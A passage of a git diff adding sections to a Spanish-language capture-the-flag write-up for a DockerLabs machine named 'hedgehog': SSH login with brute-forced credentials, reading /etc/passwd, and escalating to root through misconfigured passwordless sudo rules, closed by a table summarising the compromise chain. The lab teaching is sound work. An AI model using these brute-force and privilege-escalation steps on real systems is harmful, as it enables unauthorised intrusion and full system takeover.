@@ -203,3 +203,79 @@ Hydra ([https://github.com/vanhauser-thc/thc-hydra](https://github.com/vanhauser
 | :--- | :---: | :---: | :---: |
 | **SSH** | `22/tcp` | `tails` | `3117548331` |
 
+### 3.3 Acceso inicial vía SSH
+
+Con las credenciales obtenidas (`tails:3117548331`), se establece una sesión remota por SSH hacia la máquina objetivo:
+
+```bash
+┌──(kali㉿kali)-[~/Documentos/DOCKER-LABS/hedgehog]
+└─$ ssh tails@172.17.0.2
+tails@172.17.0.2's password: 
+Welcome to Ubuntu 24.04.1 LTS (GNU/Linux 7.1.5+kali-amd64 x86_64)
+Last login: Sun Dec 13 19:33:08 2026 from 172.17.0.1
+tails@be8b05d3a9ca:~$ whoami
+tails
+tails@be8b05d3a9ca:~$ pwd
+/home/tails
+```
+
+---
+
+## 🚀 4. Escalada de Privilegios
+
+### 4.1 Enumeración interna y movimiento lateral (`tails` → `sonic`)
+
+Una vez dentro del sistema, se enumeran los usuarios registrados en `/etc/passwd` y se verifican los permisos asignados mediante `sudo -l`:
+
+```bash
+tails@be8b05d3a9ca:~$ cut -d: -f1 /etc/passwd
+root
+daemon
+...
+ubuntu
+sonic
+tails
+
+tails@be8b05d3a9ca:~$ sudo -l
+User tails may run the following commands on be8b05d3a9ca:
+    (sonic) NOPASSWD: ALL
+```
+
+Se observa que el usuario `tails` tiene permisos para ejecutar cualquier comando como el usuario `sonic` sin necesidad de contraseña (`NOPASSWD: ALL`). Se aprovecha este permiso para obtener una shell interactiva como `sonic`:
+
+```bash
+tails@be8b05d3a9ca:~$ sudo -u sonic bash
+sonic@be8b05d3a9ca:/home/tails$ whoami
+sonic
+```
+
+---
+
+### 4.2 Escalada a administrador (`sonic` → `root`)
+
+Ya posicionados como `sonic`, se vuelven a listar los privilegios `sudo` disponibles para esta cuenta:
+
+```bash
+sonic@be8b05d3a9ca:/home/tails$ sudo -l
+User sonic may run the following commands on be8b05d3a9ca:
+    (ALL) NOPASSWD: ALL
+```
+
+El usuario `sonic` cuenta con permisos totales de administrador sin contraseña (`(ALL) NOPASSWD: ALL`), lo que permite elevar privilegios directamente a `root`:
+
+```bash
+sonic@be8b05d3a9ca:/home/tails$ sudo bash
+root@be8b05d3a9ca:/home/tails# whoami
+root
+```
+
+---
+
+## 🏁 Resumen de la Cadena de Compromiso
+
+| Fase | Vector / Técnica | Resultado |
+| :--- | :--- | :--- |
+| **1. Enumeración Web** | Inspección HTTP en puerto `80` (`curl`) | Identificación del usuario `tails` |
+| **2. Acceso Inicial** | Fuerza bruta SSH con `hydra` y `rockyou` invertido | Obtención de credenciales `tails:3117548331` |
+| **3. Movimiento Lateral** | Abuso de permisos `sudo -u sonic bash` (`NOPASSWD`) | Compromiso del usuario `sonic` |
+| **4. Escalada a Root** | Abuso de permisos `sudo bash` (`(ALL) NOPASSWD: ALL`) | Control total del sistema como `root` |
